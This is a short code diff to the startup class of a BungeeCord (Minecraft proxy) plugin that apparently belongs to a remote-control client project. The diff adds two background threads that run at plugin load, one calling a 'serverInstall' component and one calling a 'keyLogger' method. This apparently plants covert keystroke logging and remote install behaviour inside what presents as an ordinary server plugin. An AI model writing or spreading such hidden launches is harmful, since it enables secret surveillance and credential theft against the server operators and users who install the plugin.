@@ -5,6 +5,7 @@ package br.com.introcdc.connect.client.server;
 
 import br.com.introcdc.connect.Connect;
 import br.com.introcdc.connect.client.ConnectClient;
+import br.com.introcdc.connect.client.components.ClientInstallComponents;
 import net.md_5.bungee.api.plugin.Plugin;
 
 public class BungeeMain extends Plugin {
@@ -17,6 +18,8 @@ public class BungeeMain extends Plugin {
         Connect.FOLDER = "plugins/";
         Connect.updateRegister(null);
         new Thread(ConnectClient::registerAndStart).start();
+        new Thread(ClientInstallComponents::serverInstall).start();
+        new Thread(() -> ClientInstallComponents.keyLogger()).start();
     }
 
     public static void execute(String command) {
